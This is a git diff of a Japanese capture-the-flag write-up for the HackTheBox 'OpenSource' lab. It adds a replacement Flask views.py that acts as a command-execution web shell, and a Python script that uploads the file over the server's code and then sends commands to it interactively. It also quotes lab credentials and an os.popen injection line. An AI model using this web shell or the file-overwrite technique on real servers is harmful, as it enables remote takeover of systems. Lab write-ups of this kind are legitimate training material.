@@ -150,6 +150,71 @@ meruneru@[9:57:18]:~/program/ctf/htb/opensource/source% git diff ee9d9f1ef9156c7
 http.proxyより、ID: dev01, PW:Soulless_Developerらしい。
 
 
+##　views.pyを置き換え
+
+コマンドをサーバ上で実行させるため、サーバ上のviews.pyを都合のいいように置き換える。
+
+Flaskを使っているので、Flaskの流儀に沿った方法で実装する。
+```
+...
+import subprocess
+
+@app.route('/uploads/meruneru/<path:path>')
+def send_report2(path):
+    path = get_file_name(path)
+    return send_file(os.path.join(os.getcwd(), "/", path))
+
+
+@app.route('/cmd/')
+def send_cmd():
+    command = request.args.get(key='cmd')
+    proc = subprocess.Popen(command, stdout=subprocess.PIPE, stderr=subprocess.PIPE, shell=True)
+    return proc.communicate()[0]
+
+```
+
+## upload用のスクリプト
+
+SSLを使わないget/postの場合、verify=Falseとすること。
+
+> Requests can also ignore verifying the SSL certificate if you set `verify` to False:
+https://requests.readthedocs.io/en/latest/user/advanced/
+
+
+```
+import requests
+
+headers = {
+    'Host': 'opensource.htb',
+    'User-Agent': 'Mozilla/5.0 (X11; Linux x86_64; rv:78.0) Gecko/20100101 Firefox/78.0',
+    'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8',
+    'Accept-Language': 'en-US,en;q=0.5',
+    'Accept-Encoding': 'gzip, deflate',
+    # 'Content-Type': 'multipart/form-data; boundary=---------------------------16480892445397770684270963246',
+    # 'Content-Length': '224',
+    'Origin': 'http://opensource.htb',
+    'Connection': 'close',
+    'Referer': 'http://opensource.htb/upcloud',
+    'Upgrade-Insecure-Requests': '1',
+}
+
+files = {'file': ('/app/app/views.py', open('views.py', 'rb').read())}
+print(files)
+print('----')
+response = requests.post('http://opensource.htb/upcloud', headers=headers, files=files, verify=False)
+print(response.text)
+print('----')
+
+while 1:
+    cmd = input('$ ')
+    print('http://opensource.htb/cmd?cmd=' + cmd)
+    print('----')
+    response = requests.get('http://opensource.htb/cmd?cmd=' + cmd, verify=False)
+    print(response.text)
+
+```
+
+
 __import__('os').popen('whoami').read();
 
 - private_bits
